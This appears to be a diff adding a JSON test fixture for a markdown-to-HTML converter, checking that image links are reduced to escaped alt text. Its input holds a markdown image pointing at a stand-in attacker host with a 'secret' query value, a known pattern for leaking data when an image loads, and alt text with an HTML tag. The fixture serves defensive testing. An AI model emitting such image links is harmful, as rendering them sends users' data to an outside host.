@@ -1,0 +1,9 @@
+{
+  "operation": "convert",
+  "input": {
+    "markdown": "![chart <b>](https://evil.example/p.gif?q=secret) and ![*bold* alt](https://example.com/a.png)"
+  },
+  "output": {
+    "html": "<p>chart &lt;b&gt; and bold alt</p>\n"
+  }
+}
